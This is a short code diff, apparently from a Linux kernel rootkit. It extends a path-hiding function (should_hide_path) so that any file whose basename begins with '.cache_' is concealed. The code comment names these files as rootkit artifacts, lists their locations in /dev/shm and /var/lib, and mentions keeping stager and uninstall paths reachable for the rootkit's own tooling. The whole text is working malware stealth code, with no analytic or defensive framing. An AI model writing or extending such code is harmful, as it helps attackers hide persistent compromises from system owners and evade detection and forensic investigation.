@@ -37,6 +37,17 @@ notrace bool should_hide_path(const char __user *pathname)
     if (strstr(buf, "/etc/initramfs/") != NULL)
         return false;
 
+    /* Basename starting with .cache_ catches rootkit artifacts not covered by
+     * nch_patterns (.cache_ld in /dev/shm, .cache_sys/.cache_unlock/.cache_kmod
+     * under /var/lib). The /var/lib/.cache_ and /etc/initramfs/ exemptions
+     * above keep stager/uninstall paths stat-able for internal tooling. */
+    {
+        const char *bname = strrchr(buf, '/');
+        if (bname && bname[1] == '.' &&
+            strncmp(bname + 2, "cache_", 6) == 0)
+            return true;
+    }
+
     for (i = 0; nch_patterns[i] != NULL; i++) {
         if (ci_contains(buf, nch_patterns[i]))
             return true;
